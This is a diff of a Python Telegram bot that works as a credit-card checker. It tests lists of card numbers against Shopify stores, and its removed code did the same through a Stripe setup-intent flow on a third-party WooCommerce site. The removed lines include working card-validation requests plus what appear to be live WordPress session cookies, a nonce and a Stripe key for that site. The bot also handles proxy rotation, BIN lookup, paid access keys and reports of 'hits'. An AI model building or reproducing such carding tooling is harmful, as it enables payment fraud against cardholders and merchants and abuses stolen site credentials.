@@ -6,14 +6,15 @@
 ║   Engine: aiogram 3.x (async)        ║
 ╚══════════════════════════════════════╝
 
-V7.2:
+V7.3 — Shopify-only. AU gate removed.
+  • asyncio.Lock() crash fixed (now threading.Lock for file ops)
   • Error cards retried 3x before counted as error.
   • Every crash path wrapped — polling never dies.
   • Dashboard price row fixed, hit builder robust.
   • Callback handlers hardened, FSM safe, file IO guarded.
 """
 import asyncio, io, itertools, json, logging, os, random, re, sqlite3
-import string, threading, time, uuid
+import string, threading, time
 from datetime import datetime, timezone, timedelta
 from html import escape as _html_escape
 from typing import Optional
@@ -64,6 +65,13 @@ F_SITES = "sites.json"
 F_APIS  = "api.json"
 F_PROXY = "proxy.json"
 
+# --- threading locks for file I/O (sync, no event-loop dependency) ---
+_file_locks = {
+    F_SITES: threading.Lock(),
+    F_APIS:  threading.Lock(),
+    F_PROXY: threading.Lock(),
+}
+
 SEED_APIS = [
     "https://zyeleo-api.onrender.com",
     "https://zyeleo-api-1.onrender.com",
@@ -110,29 +118,9 @@ SEED_SITES = [
     "https://picapicatx.com",
 ]
 
-SEED_AU_GATEWAYS = [
-    {
-        "name": "EarlyLearning",
-        "pk_key": "pk_test_51LGShDDyaLrjkeNa24KnDiDeOZekDxWCD9SBHcLjE46W7sNtjUXoqTpKuoRYUSA8TDzoaVdVCAqA6OCTiNef3hOj00aI7mpqEd",
-        "ajax_url": "https://earlylearningcafe.com/wp-admin/admin-ajax.php",
-        "nonce": "05797cb7f0",
-        "cookies": {
-            "wordpress_sec_501af1f0f253ec649f322a4d5f08b584": "ahmedsarla%7C1776181894%7CW2nHIaScykhr6hjUSUnl6RkYQUeNIVj4yXRLpbTvgr0%7C32b89c3ca1d4c97d7b6f5c1d5c56bcd834c0d920f871ba6c5766a223336b00e3",
-            "__wpdm_client": "965d4edd035a3fac1e14e6fc7fde0c38",
-            "wordpress_logged_in_501af1f0f253ec649f322a4d5f08b584": "ahmedsarla%7C1776181894%7CW2nHIaScykhr6hjUSUnl6RkYQUeNIVj4yXRLpbTvgr0%7C36ac8c246cdd632d00499205912dea2b04df6b45ea9483a4674b8d0b8b834951",
-        },
-    },
-]
-
 # ══════════════════════════════════════════════════════════════════════════════
-# FILE PERSISTENCE
+# FILE PERSISTENCE  (all sync — no asyncio involved)
 # ══════════════════════════════════════════════════════════════════════════════
-_file_locks = {
-    F_SITES: asyncio.Lock(),
-    F_APIS:  asyncio.Lock(),
-    F_PROXY: asyncio.Lock(),
-}
-
 def _read_lines(path: str) -> list[str]:
     try:
         if not os.path.exists(path): return []
@@ -180,7 +168,7 @@ def _seed_files_if_missing():
         log.warning(f"seed: {e}")
 
 # ══════════════════════════════════════════════════════════════════════════════
-# LOGGING (must be before any log call)
+# LOGGING
 # ══════════════════════════════════════════════════════════════════════════════
 logging.basicConfig(format="%(asctime)s [%(levelname)s] %(message)s", level=logging.INFO)
 log = logging.getLogger(__name__)
@@ -275,28 +263,14 @@ def db_init():
                 bulk INTEGER DEFAULT 0, single INTEGER DEFAULT 0,
                 PRIMARY KEY(uid,date)
             );
-            CREATE TABLE IF NOT EXISTS au_gateways (
-                name TEXT PRIMARY KEY, pk_key TEXT, ajax_url TEXT, nonce TEXT,
-                cookies TEXT, enabled INTEGER DEFAULT 1, created INTEGER
-            );
             CREATE TABLE IF NOT EXISTS bin_cache (
                 b6 TEXT PRIMARY KEY, info TEXT, ts INTEGER
             );
             """)
-            for g in SEED_AU_GATEWAYS:
-                try:
-                    c.execute("""INSERT OR IGNORE INTO au_gateways(name,pk_key,ajax_url,nonce,cookies,enabled,created)
-                                 VALUES(?,?,?,?,?,1,?)""",
-                              (g["name"], g["pk_key"], g["ajax_url"], g["nonce"],
-                               json.dumps(g["cookies"]), int(time.time())))
-                except Exception: pass
     except Exception as e:
         log.error(f"db_init: {e}")
 
 db_init()
-
-def _row_dict(row):
-    return dict(row) if row else None
 
 def db_upsert_user(uid, uname):
     try:
@@ -427,10 +401,9 @@ def db_stats():
             tp = c.execute("SELECT COUNT(*) FROM users WHERE plan='premium' AND expires>?",
                            (int(time.time()),)).fetchone()[0]
             tk = c.execute("SELECT COUNT(*) FROM keys").fetchone()[0]
-            tag = c.execute("SELECT COUNT(*) FROM au_gateways WHERE enabled=1").fetchone()[0]
-        return tu, tp, tk, tag
+        return tu, tp, tk
     except Exception:
-        return 0, 0, 0, 0
+        return 0, 0, 0
 
 def db_all_users():
     try:
@@ -443,34 +416,6 @@ def db_all_uids():
         with dbc() as c:
             return [r["uid"] for r in c.execute("SELECT uid FROM users").fetchall()]
     except Exception: return []
-
-def db_au_gateways(enabled_only=True):
-    try:
-        q = "SELECT * FROM au_gateways WHERE enabled=1" if enabled_only else "SELECT * FROM au_gateways"
-        with dbc() as c: return [dict(r) for r in c.execute(q).fetchall()]
-    except Exception: return []
-
-def db_add_au_gateway(name, pk_key, ajax_url, nonce, cookies_json):
-    try:
-        with _dbl, dbc() as c:
-            try:
-                c.execute("""INSERT INTO au_gateways(name,pk_key,ajax_url,nonce,cookies,enabled,created)
-                             VALUES(?,?,?,?,?,1,?)""",
-                          (name, pk_key, ajax_url, nonce, cookies_json, int(time.time())))
-                return True
-            except sqlite3.IntegrityError:
-                c.execute("""UPDATE au_gateways SET pk_key=?, ajax_url=?, nonce=?, cookies=?, enabled=1
-                             WHERE name=?""", (pk_key, ajax_url, nonce, cookies_json, name))
-                return True
-    except Exception as e:
-        log.warning(f"add_au_gateway: {e}")
-        return False
-
-def db_del_au_gateway(name):
-    try:
-        with _dbl, dbc() as c:
-            return c.execute("DELETE FROM au_gateways WHERE name=?", (name,)).rowcount
-    except Exception: return 0
 
 def db_bin_get(b6):
     try:
@@ -489,17 +434,17 @@ def db_bin_set(b6, info):
     except Exception: pass
 
 # ══════════════════════════════════════════════════════════════════════════════
-# RUNTIME
+# RUNTIME STATE
 # ══════════════════════════════════════════════════════════════════════════════
 _api_lock   = threading.Lock()
 _site_lock  = threading.Lock()
 _api_cycle  = None
 _site_cycle = None
 
-_bulk_active:   dict[int, bool]              = {}
-_bulk_stop:     dict[int, threading.Event]    = {}
-_running_tasks: dict[int, set]                = {}
-_user_cards:    dict[int, dict]               = {}
+_bulk_active:   dict[int, bool]           = {}
+_bulk_stop:     dict[int, threading.Event] = {}
+_running_tasks: dict[int, set]             = {}
+_user_cards:    dict[int, dict]            = {}
 
 _api_alive:  dict[str, bool] = {}
 _api_fails:  dict[str, int]  = {}
@@ -615,13 +560,13 @@ async def _lookup_bin(b6: str) -> str:
                         if r.status != 200: continue
                         d = await r.json(content_type=None)
                         if not d: continue
-                        scheme = (d.get("scheme") or d.get("brand") or "").upper()
-                        bank   = (d.get("bank") or {}).get("name","") if isinstance(d.get("bank"), dict) else (d.get("bank","") or "")
-                        country= (d.get("country") or {}).get("name","") if isinstance(d.get("country"), dict) else (d.get("country","") or "")
-                        emoji  = (d.get("country") or {}).get("emoji","") if isinstance(d.get("country"), dict) else ""
-                        brand  = d.get("brand","") or ""
-                        typ    = d.get("type","") or ""
-                        level  = d.get("level","") or ""
+                        scheme  = (d.get("scheme") or d.get("brand") or "").upper()
+                        bank    = (d.get("bank") or {}).get("name","") if isinstance(d.get("bank"), dict) else (d.get("bank","") or "")
+                        country = (d.get("country") or {}).get("name","") if isinstance(d.get("country"), dict) else (d.get("country","") or "")
+                        emoji   = (d.get("country") or {}).get("emoji","") if isinstance(d.get("country"), dict) else ""
+                        brand   = d.get("brand","") or ""
+                        typ     = d.get("type","") or ""
+                        level   = d.get("level","") or ""
                         bits = [x for x in [scheme, level.title(), typ.title(), brand.title(), bank, country, emoji] if x]
                         info = " ▸ ".join(bits) or "Unknown"
                         db_bin_set(b6, info)
@@ -632,7 +577,7 @@ async def _lookup_bin(b6: str) -> str:
     return "Unknown"
 
 # ══════════════════════════════════════════════════════════════════════════════
-# SHOPIFY / STRIPE
+# SHOPIFY
 # ══════════════════════════════════════════════════════════════════════════════
 async def call_shopify(cc: str, site: str, proxy: str = "", stop: threading.Event = None) -> dict:
     try:
@@ -672,104 +617,6 @@ async def call_shopify(cc: str, site: str, proxy: str = "", stop: threading.Even
         log.warning(f"call_shopify crash: {e}")
         return {"Response":"FAILED","Status":"false"}
 
-UA_MOBILE = ('Mozilla/5.0 (Linux; Android 10; K) AppleWebKit/537.36 '
-             '(KHTML, like Gecko) Chrome/139.0.0.0 Mobile Safari/537.36')
-
-def check_stripe_auth_sync(cc_full: str, gateways: list, proxy: str = "",
-                           stop: threading.Event = None) -> dict:
-    try:
-        parts = cc_full.strip().split('|')
-        cc, mm, yy, cvv = parts[0], parts[1], parts[2], parts[3].replace('.', '')
-    except Exception:
-        return {"Response":"Invalid format","Status":"false","Kind":"ERROR","Brand":"UNKNOWN"}
-
-    try:
-        session = requests.Session()
-        if proxy: session.proxies = {"http": proxy, "https": proxy}
-    except Exception:
-        return {"Response":"Session error","Status":"false","Kind":"ERROR","Brand":"UNKNOWN"}
-
-    for gw in gateways:
-        try:
-            if stop and stop.is_set():
-                return {"Response":"STOPPED","Status":"false","Kind":"ERROR","Brand":"UNKNOWN"}
-            current_pk    = gw.get("pk_key","") or ""
-            ajax_url      = gw.get("ajax_url","") or ""
-            current_nonce = gw.get("nonce","") or ""
-            if not current_pk: continue
-            try:
-                cookies = json.loads(gw.get("cookies") or "{}")
-                for k, v in cookies.items(): session.cookies.set(k, str(v))
-            except Exception: pass
-            guid = str(uuid.uuid4()); muid = str(uuid.uuid4()); sid = str(uuid.uuid4())
-            ele_id = f"src_{random.getrandbits(128):032x}"
-
-            h1 = {'User-Agent':UA_MOBILE,'Accept':'application/json',
-                  'Referer':'https://js.stripe.com/',
-                  'Content-Type':'application/x-www-form-urlencoded',
-                  'Origin':'https://js.stripe.com'}
-            d1 = {
-                'type':'card','card[number]':cc,'card[cvc]':cvv,
-                'card[exp_year]':yy,'card[exp_month]':mm,
-                'allow_redisplay':'unspecified',
-                'billing_details[address][postal_code]':str(random.randint(10000,99999)),
-                'billing_details[address][country]':'US',
-                'payment_user_agent':'stripe.js/c1fbe29896; stripe-js-v3/c1fbe29896; payment-element; deferred-intent',
-                'time_on_page':str(random.randint(10000,99999)),
-                'client_attribution_metadata[client_session_id]':ele_id,
-                'client_attribution_metadata[merchant_integration_source]':'elements',
-                'client_attribution_metadata[merchant_integration_subtype]':'payment-element',
-                'client_attribution_metadata[merchant_integration_version]':'2021',
-                'guid':guid,'muid':muid,'sid':sid,
-                'key':current_pk,'_stripe_version':'2024-06-20',
-            }
-            r1 = session.post('https://api.stripe.com/v1/payment_methods',
-                              headers=h1, data=d1, timeout=20)
-            try: res1 = r1.json()
-            except Exception: continue
-            if "error" in res1:
-                msg = res1["error"].get("message", "Declined")
-                if "security code is" in msg.lower():
-                    return {"Response":msg,"Status":"false","Kind":"LIVE",
-                            "Brand":res1.get("card",{}).get("brand","UNKNOWN"),
-                            "Gateway":f"Stripe Auth ▸ {gw.get('name','?')}"}
-                continue
-            pm_id = res1.get("id",""); brand = res1.get("card",{}).get("brand","UNKNOWN")
-            if not pm_id: continue
-            h2 = {'User-Agent':UA_MOBILE,'Accept':'*/*',
-                  'Content-Type':'application/x-www-form-urlencoded; charset=UTF-8',
-                  'X-Requested-With':'XMLHttpRequest','Referer':ajax_url}
-            d2 = {'action':'create_and_confirm_setup_intent',
-                  'wc-stripe-payment-method':pm_id,
-                  'wc-stripe-payment-type':'card',
-                  '_ajax_nonce':current_nonce}
-            final_ajax = f"{ajax_url}?wc-ajax=wc_stripe_create_and_confirm_setup_intent"
-            r2 = session.post(final_ajax, headers=h2, data=d2, timeout=25)
-            if r2.status_code == 429: continue
-            try: res2 = r2.json()
-            except Exception: continue
-
-            success    = res2.get('success', False)
-            status_val = res2.get('data', {}).get('status', 'unknown')
-            if success or status_val == 'succeeded':
-                return {"Response":"Payment method added","Status":"true","Kind":"APPROVED",
-                        "Brand":brand,"Gateway":f"Stripe Auth ▸ {gw.get('name','?')}"}
-            try: msg = res2.get('data', {}).get('message', '') or res2.get('message', 'Declined')
-            except Exception: msg = "Declined"
-            ml = msg.lower()
-            if "authenticate" in ml or "challenge" in ml or "3d" in ml:
-                return {"Response":"3DS Required","Status":"false","Kind":"3DS",
-                        "Brand":brand,"Gateway":f"Stripe Auth ▸ {gw.get('name','?')}"}
-            if "security code is" in ml:
-                return {"Response":msg,"Status":"false","Kind":"LIVE","Brand":brand,
-                        "Gateway":f"Stripe Auth ▸ {gw.get('name','?')}"}
-            return {"Response":msg or "Declined","Status":"false","Kind":"DECLINED",
-                    "Brand":brand,"Gateway":f"Stripe Auth ▸ {gw.get('name','?')}"}
-        except Exception as e:
-            log.debug(f"AU gw {gw.get('name')} err: {e}")
-            continue
-    return {"Response":"All gateways failed","Status":"false","Kind":"ERROR","Brand":"UNKNOWN"}
-
 def classify(r: dict) -> str:
     try:
         resp = r.get("Response",""); st = r.get("Status","false")
@@ -781,12 +628,6 @@ def classify(r: dict) -> str:
         return "declined"
     except Exception:
         return "error"
-
-def classify_au(r: dict) -> str:
-    try:
-        return {"APPROVED":"approved","LIVE":"approved","3DS":"threeds",
-                "DECLINED":"dead","ERROR":"error"}.get(r.get("Kind","ERROR"),"error")
-    except Exception: return "error"
 
 # ══════════════════════════════════════════════════════════════════════════════
 # CARD PARSER
@@ -858,8 +699,7 @@ def build_hit(uname, uid, cc, result, kind, bin_info, gate="Shopify"):
         resp  = result.get("Response","?")
         price = result.get("Price", "") or ""
         curr  = result.get("Currency", "") or ""
-        gw    = result.get("Gateway", gate)
-        gate_line = f"{gw} ▸ {price} {curr}".strip() if price else gw
+        gate_line = f"{gate} ▸ {price} {curr}".strip() if price else gate
         body = (f"💳 <code>{cc}</code>\n{D2}\n"
                 f"◈ Gᴀᴛᴇ  ▸ {gate_line}\n"
                 f"◈ Rᴇꜱᴘ  ▸ <b>{resp}</b>\n"
@@ -904,53 +744,44 @@ def build_results_file(uname, uid, total, start_ts, charged, approved, threeds, 
 def kb_main(uid: int) -> InlineKeyboardMarkup:
     b = InlineKeyboardBuilder()
     if uid in ADMIN_IDS:
-        b.row(btn("👑 Aᴅᴍɪɴ Pᴀɴᴇʟ", cb="adm_panel", style="danger"))
-    b.row(btn("🔍 Cʜᴇᴄᴋᴇʀ", cb="menu_checker", style="primary"),
-          btn("💎 Bᴜʏ Pʀᴇᴍɪᴜᴍ", cb="menu_buy", style="success"))
-    b.row(btn("🛠️ Tᴏᴏʟꜱ", cb="menu_tools", style="primary"),
-          btn("📊 Sᴛᴀᴛꜱ", cb="menu_stats", style="primary"))
+        b.row(btn("👑 Aᴅᴍɪɴ Pᴀɴᴇʟ", cb="adm_panel"))
+    b.row(btn("🔍 Cʜᴇᴄᴋᴇʀ", cb="menu_checker"),
+          btn("💎 Bᴜʏ Pʀᴇᴍɪᴜᴍ", cb="menu_buy"))
+    b.row(btn("🛠️ Tᴏᴏʟꜱ", cb="menu_tools"),
+          btn("📊 Sᴛᴀᴛꜱ", cb="menu_stats"))
     b.row(btn("📢 Cʜᴀɴɴᴇʟ", url=f"https://t.me/{OWNER_CHAN.lstrip('@')}"),
           btn("🆘 Sᴜᴘᴘᴏʀᴛ", url=f"https://t.me/{OWNER_TG.lstrip('@')}"))
     return b.as_markup()
 
 def kb_checker() -> InlineKeyboardMarkup:
     b = InlineKeyboardBuilder()
-    b.row(btn("🛒 Sʜᴏᴘɪꜰʏ Gᴀᴛᴇ", cb="gate_shopify", style="success"))
-    b.row(btn("🔙 Bᴀᴄᴋ", cb="menu_main", style="danger"))
+    b.row(btn("🛒 Sʜᴏᴘɪꜰʏ Gᴀᴛᴇ", cb="gate_shopify"))
+    b.row(btn("🔙 Bᴀᴄᴋ", cb="menu_main"))
     return b.as_markup()
 
 def kb_site_mode() -> InlineKeyboardMarkup:
     b = InlineKeyboardBuilder()
     b.row(btn("🤖 Bᴏᴛ Sɪᴛᴇꜱ", cb="site_bot"),
           btn("🔗 Cᴜꜱᴛᴏᴍ Sɪᴛᴇ", cb="site_custom"))
-    b.row(btn("🔙 Bᴀᴄᴋ", cb="menu_checker", style="danger"))
+    b.row(btn("🔙 Bᴀᴄᴋ", cb="menu_checker"))
     return b.as_markup()
 
 def kb_proxy_mode() -> InlineKeyboardMarkup:
     b = InlineKeyboardBuilder()
-    b.row(btn("✅ Wɪᴛʜ Pʀᴏxʏ", cb="pxy_yes", style="success"),
-          btn("🚫 Nᴏ Pʀᴏxʏ", cb="pxy_no", style="danger"))
-    b.row(btn("🔙 Bᴀᴄᴋ", cb="site_mode_back", style="danger"))
-    return b.as_markup()
-
-def kb_au_proxy() -> InlineKeyboardMarkup:
-    b = InlineKeyboardBuilder()
-    if _read_lines(F_PROXY):
-        b.row(btn("✅ Wɪᴛʜ Pʀᴏxʏ", cb="pxy_yes", style="success"),
-              btn("🚫 Nᴏ Pʀᴏxʏ", cb="pxy_no", style="danger"))
-    else:
-        b.row(btn("🚫 Nᴏ Pʀᴏxʏ", cb="pxy_no", style="danger"))
+    b.row(btn("✅ Wɪᴛʜ Pʀᴏxʏ", cb="pxy_yes"),
+          btn("🚫 Nᴏ Pʀᴏxʏ", cb="pxy_no"))
+    b.row(btn("🔙 Bᴀᴄᴋ", cb="site_mode_back"))
     return b.as_markup()
 
 def kb_stop(uid: int) -> InlineKeyboardMarkup:
     b = InlineKeyboardBuilder()
-    b.row(btn("⛔ Sᴛᴏᴘ Cʜᴇᴄᴋɪɴɢ", cb=f"stop_{uid}", style="danger"))
+    b.row(btn("⛔ Sᴛᴏᴘ Cʜᴇᴄᴋɪɴɢ", cb=f"stop_{uid}"))
     return b.as_markup()
 
 def kb_done() -> InlineKeyboardMarkup:
     b = InlineKeyboardBuilder()
-    b.row(btn("✅ Cᴏᴍᴘʟᴇᴛᴇᴅ", cb="noop", style="success"),
-          btn("🏠 Mᴇɴᴜ", cb="menu_main", style="primary"))
+    b.row(btn("✅ Cᴏᴍᴘʟᴇᴛᴇᴅ", cb="noop"),
+          btn("🏠 Mᴇɴᴜ", cb="menu_main"))
     return b.as_markup()
 
 def kb_admin() -> InlineKeyboardMarkup:
@@ -959,17 +790,16 @@ def kb_admin() -> InlineKeyboardMarkup:
           btn("🔑 Kᴇʏꜱ", cb="adm_keys"))
     b.row(btn("🌐 Pʀᴏxɪᴇꜱ", cb="adm_proxies"),
           btn("🔗 Sɪᴛᴇꜱ", cb="adm_sites"))
-    b.row(btn("📡 Aᴘɪꜱ", cb="adm_apis"),
-          btn("🔐 AU Gᴀᴛᴇꜱ", cb="adm_au"))
+    b.row(btn("📡 Aᴘɪꜱ", cb="adm_apis"))
     b.row(btn("📢 Bʀᴏᴀᴅᴄᴀꜱᴛ", cb="adm_bc"))
-    b.row(btn("🩺 API Hᴇᴀʟᴛʜ", cb="adm_health", style="success"),
-          btn("🔄 Sᴡᴇᴇᴘ Pʀᴏxɪᴇꜱ", cb="adm_sweep", style="success"))
-    b.row(btn("🏠 Mᴇɴᴜ", cb="menu_main", style="danger"))
+    b.row(btn("🩺 API Hᴇᴀʟᴛʜ", cb="adm_health"),
+          btn("🔄 Sᴡᴇᴇᴘ Pʀᴏxɪᴇꜱ", cb="adm_sweep"))
+    b.row(btn("🏠 Mᴇɴᴜ", cb="menu_main"))
     return b.as_markup()
 
 def kb_back(target="menu_main") -> InlineKeyboardMarkup:
     b = InlineKeyboardBuilder()
-    b.row(btn("🔙 Bᴀᴄᴋ", cb=target, style="danger"))
+    b.row(btn("🔙 Bᴀᴄᴋ", cb=target))
     return b.as_markup()
 
 # ══════════════════════════════════════════════════════════════════════════════
@@ -1003,7 +833,7 @@ def guard_admin_msg(msg: Message) -> bool:
     except Exception: return False
 
 # ══════════════════════════════════════════════════════════════════════════════
-# /start
+# /start  /help
 # ══════════════════════════════════════════════════════════════════════════════
 @router.message(CommandStart())
 @router.message(Command("help"))
@@ -1031,7 +861,6 @@ async def cmd_start(msg: Message, state: FSMContext):
             f"◈ Pʟᴀɴ   ▸ {db_plan_label(uid)}\n{D2}\n"
             f"{welcome_line}"
             f"◈ /chk  ▸ Sʜᴏᴘɪꜰʏ Gᴀᴛᴇ\n"
-            f"◈ /au   ▸ Sᴛʀɪᴘᴇ AUᴛʜ\n"
             f"◈ /bin  ▸ Bɪɴ Lᴏᴏᴋᴜᴘ\n{D2}\n"
             f"◈ Oᴡɴᴇʀ  ▸ {OWNER_TG}\n"
             f"◈ Cʜᴀɴ   ▸ {OWNER_CHAN}"
@@ -1044,7 +873,7 @@ async def cmd_start(msg: Message, state: FSMContext):
         except Exception: pass
 
 # ══════════════════════════════════════════════════════════════════════════════
-# /redeem /mykey
+# /redeem  /mykey
 # ══════════════════════════════════════════════════════════════════════════════
 @router.message(Command("redeem"))
 async def cmd_redeem(msg: Message):
@@ -1089,7 +918,7 @@ async def cmd_mykey(msg: Message):
         log.warning(f"cmd_mykey: {e}")
 
 # ══════════════════════════════════════════════════════════════════════════════
-# /chk
+# /chk — Shopify checker
 # ══════════════════════════════════════════════════════════════════════════════
 @router.message(Command("chk"))
 async def cmd_chk(msg: Message):
@@ -1154,55 +983,6 @@ async def cmd_chk(msg: Message):
         except Exception: pass
 
 # ══════════════════════════════════════════════════════════════════════════════
-# /au
-# ══════════════════════════════════════════════════════════════════════════════
-@router.message(Command("au"))
-async def cmd_au(msg: Message):
-    try:
-        if not guard_premium_msg(msg): return
-        uid = msg.from_user.id
-        parts = msg.text.strip().split(maxsplit=1)
-        cards = []
-        if len(parts) > 1:
-            card = parse_card(parts[1])
-            if card: cards = [card]
-        if not cards and msg.reply_to_message:
-            rm = msg.reply_to_message
-            if rm.document:
-                wait = await msg.reply("⏳ Rᴇᴀᴅɪɴɢ ꜰɪʟᴇ…")
-                fi = await bot.get_file(rm.document.file_id)
-                bio = io.BytesIO()
-                await bot.download_file(fi.file_path, bio)
-                raw = bio.getvalue().decode("utf-8", errors="ignore")
-                cards = parse_cards(raw)
-                try: await wait.delete()
-                except Exception: pass
-            elif rm.text:
-                cards = parse_cards(rm.text)
-        if not cards:
-            await msg.reply(panel("📌 Uꜱᴀɢᴇ",
-                "◈ /au cc|mm|yy|cvv\n◈ /au  (ʀᴇᴘʟʏ ᴛᴏ .ᴛxᴛ ꜰɪʟᴇ)"))
-            return
-        if len(cards) > BULK_CHUNK:
-            excess = len(cards) - BULK_CHUNK
-            overflow = cards[BULK_CHUNK:]
-            cards = cards[:BULK_CHUNK]
-            of_txt = "\n".join(overflow)
-            await bot.send_document(msg.chat.id,
-                BufferedInputFile(of_txt.encode(), filename=f"remaining_{excess}.txt"),
-                caption=panel("📦 Rᴇᴍᴀɪɴɪɴɢ", f"◈ Bᴀᴄᴋ ▸ {excess}"))
-        gws = db_au_gateways()
-        if not gws:
-            await msg.reply(panel("❌ Nᴏ AU Gᴀᴛᴇᴡᴀʏꜱ", "◈ Aᴅᴍɪɴ ᴍᴜꜱᴛ ᴀᴅᴅ ᴏɴᴇ ᴠɪᴀ /addau")); return
-        _user_cards[uid] = {"cards": cards, "gate": "au", "site": ""}
-        await msg.reply(panel("🔐 Sᴛʀɪᴘᴇ Aᴜᴛʜ",
-            f"◈ Cᴀʀᴅꜱ  ▸ {len(cards)}\n"
-            f"◈ Gᴀᴛᴇꜱ  ▸ {len(gws)} ᴀᴠᴀɪʟᴀʙʟᴇ\n{D2}\n"
-            f"◈ Cʜᴏᴏꜱᴇ ᴘʀᴏxʏ ᴍᴏᴅᴇ:"), reply_markup=kb_au_proxy())
-    except Exception as e:
-        log.warning(f"cmd_au: {e}")
-
-# ══════════════════════════════════════════════════════════════════════════════
 # /bin
 # ══════════════════════════════════════════════════════════════════════════════
 @router.message(Command("bin"))
@@ -1226,7 +1006,7 @@ async def cmd_bin(msg: Message):
         log.warning(f"cmd_bin: {e}")
 
 # ══════════════════════════════════════════════════════════════════════════════
-# ADMIN
+# ADMIN COMMANDS
 # ══════════════════════════════════════════════════════════════════════════════
 @router.message(Command("genkey"))
 async def cmd_genkey(msg: Message):
@@ -1248,7 +1028,7 @@ async def cmd_genkey(msg: Message):
         keys_txt = "\n".join(f"◈ <code>{k}</code>" for k in keys)
         await msg.reply(panel("🔑 Kᴇʏꜱ Gᴇɴᴇʀᴀᴛᴇᴅ",
             f"◈ Pʟᴀɴ ▸ {plan.title()}\n◈ Dᴀʏꜱ ▸ {days}\n"
-            f"◈ Mᴀx Usᴇʀs ▸ {max_u} (ᴅɪꜱᴛɪɴᴄᴛ)\n◈ Qᴛʏ ▸ {qty}\n{D2}\n{keys_txt}\n{D2}\n"
+            f"◈ Mᴀx Usᴇʀs ▸ {max_u}\n◈ Qᴛʏ ▸ {qty}\n{D2}\n{keys_txt}\n{D2}\n"
             f"💡 /redeem KEY"))
     except Exception as e:
         log.warning(f"cmd_genkey: {e}")
@@ -1302,7 +1082,7 @@ async def cmd_addsite(msg: Message):
             await msg.reply(panel("📌 Uꜱᴀɢᴇ",
                 "◈ /addsite https://store.com\n◈ Rᴇᴘʟʏ ᴛᴏ .ᴛxᴛ ꜰɪʟᴇ")); return
         added = 0; total_in = 0
-        async with _file_locks[F_SITES]:
+        with _file_locks[F_SITES]:
             for line in text.splitlines():
                 u = line.strip().rstrip("/")
                 if not u: continue
@@ -1325,7 +1105,7 @@ async def cmd_addapi(msg: Message):
         elif len(msg.text.strip().split()) > 1:
             text = " ".join(msg.text.strip().split()[1:])
         added = 0
-        async with _file_locks[F_APIS]:
+        with _file_locks[F_APIS]:
             for line in text.splitlines():
                 u = line.strip()
                 if not u: continue
@@ -1352,13 +1132,13 @@ async def cmd_delapi(msg: Message):
         arg = parts[1].strip()
         if arg.lower() == "parked":
             parked = [u for u in _read_lines(F_APIS) if not _api_alive.get(u, True)]
-            async with _file_locks[F_APIS]:
+            with _file_locks[F_APIS]:
                 existing = _read_lines(F_APIS)
                 existing = [u for u in existing if _api_alive.get(u, True)]
                 _write_lines(F_APIS, existing)
             _refresh_api()
             await msg.reply(panel("🗑 Pᴀʀᴋᴇᴅ APIs Pᴜʀɢᴇᴅ", f"◈ Rᴇᴍᴏᴠᴇᴅ ▸ {len(parked)}")); return
-        async with _file_locks[F_APIS]:
+        with _file_locks[F_APIS]:
             ok = _remove_line(F_APIS, arg)
         _refresh_api()
         await msg.reply(panel("🗑 API Dᴇʟᴇᴛᴇᴅ" if ok else "❌ Nᴏᴛ Fᴏᴜɴᴅ",
@@ -1383,7 +1163,7 @@ async def cmd_addpxy(msg: Message):
         if not text and len(msg.text.strip().split()) > 1:
             text = " ".join(msg.text.strip().split()[1:]).replace(",", "\n")
         added = 0
-        async with _file_locks[F_PROXY]:
+        with _file_locks[F_PROXY]:
             for line in text.splitlines():
                 p = normalise_proxy(line)
                 if p and _append_line(F_PROXY, p): added += 1
@@ -1441,77 +1221,6 @@ async def cmd_apihealth(msg: Message):
     except Exception as e:
         log.warning(f"cmd_apihealth: {e}")
 
-@router.message(Command("addau"))
-async def cmd_addau(msg: Message):
-    try:
-        if not guard_admin_msg(msg): return
-        text = ""
-        if msg.reply_to_message and msg.reply_to_message.text:
-            text = msg.reply_to_message.text
-        elif len(msg.text.strip().split(maxsplit=1)) > 1:
-            text = msg.text.strip().split(maxsplit=1)[1]
-        if not text.strip():
-            await msg.reply(panel("📌 Uꜱᴀɢᴇ — AU Gᴀᴛᴇᴡᴀʏ",
-                "◈ /addau name|pk_key|ajax_url|nonce|cookies")); return
-        added = 0; errors = []
-        for line in text.splitlines():
-            line = line.strip()
-            if not line: continue
-            parts = line.split("|")
-            if len(parts) < 4:
-                errors.append(f"skip: {line[:40]}"); continue
-            name, pk_key, ajax_url, nonce = parts[0].strip(), parts[1].strip(), parts[2].strip(), parts[3].strip()
-            cookies_raw = parts[4].strip() if len(parts) > 4 else ""
-            cookies_json = "{}"
-            if cookies_raw:
-                if cookies_raw.startswith("{"): cookies_json = cookies_raw
-                else:
-                    cd = {}
-                    for pair in cookies_raw.split(";"):
-                        pair = pair.strip()
-                        if "=" in pair:
-                            k, v = pair.split("=", 1); cd[k.strip()] = v.strip()
-                    cookies_json = json.dumps(cd)
-            if db_add_au_gateway(name, pk_key, ajax_url, nonce, cookies_json): added += 1
-            else: errors.append(f"fail: {name}")
-        body = f"◈ Aᴅᴅᴇᴅ ▸ {added}\n◈ Tᴏᴛᴀʟ ▸ {len(db_au_gateways(False))}"
-        if errors: body += f"\n{D2}\n" + "\n".join(errors[:5])
-        await msg.reply(panel("✅ AU Gᴀᴛᴇᴡᴀʏꜱ Aᴅᴅᴇᴅ", body))
-    except Exception as e:
-        log.warning(f"cmd_addau: {e}")
-
-@router.message(Command("delau"))
-async def cmd_delau(msg: Message):
-    try:
-        if not guard_admin_msg(msg): return
-        parts = msg.text.strip().split(maxsplit=1)
-        if len(parts) < 2:
-            await msg.reply("Usage: /delau <name>"); return
-        name = parts[1].strip()
-        n = db_del_au_gateway(name)
-        await msg.reply(panel("🗑 AU Gᴀᴛᴇᴡᴀʏ Dᴇʟᴇᴛᴇᴅ" if n else "❌ Nᴏᴛ Fᴏᴜɴᴅ",
-            f"◈ Nᴀᴍᴇ ▸ <code>{name}</code>"))
-    except Exception as e:
-        log.warning(f"cmd_delau: {e}")
-
-@router.message(Command("aukeys"))
-@router.message(Command("augates"))
-async def cmd_aukeys(msg: Message):
-    try:
-        if not guard_admin_msg(msg): return
-        gws = db_au_gateways(False)
-        if not gws:
-            await msg.reply(panel("📡 AU Gᴀᴛᴇᴡᴀʏꜱ", "◈ Nᴏɴᴇ ᴄᴏɴꜰɪɢᴜʀᴇᴅ.")); return
-        lines = []
-        for g in gws:
-            status = "✅" if g.get("enabled") else "❌"
-            pk_full = g["pk_key"] or "(none)"
-            pk_short = pk_full[:24] + "..." if len(pk_full) > 27 else pk_full
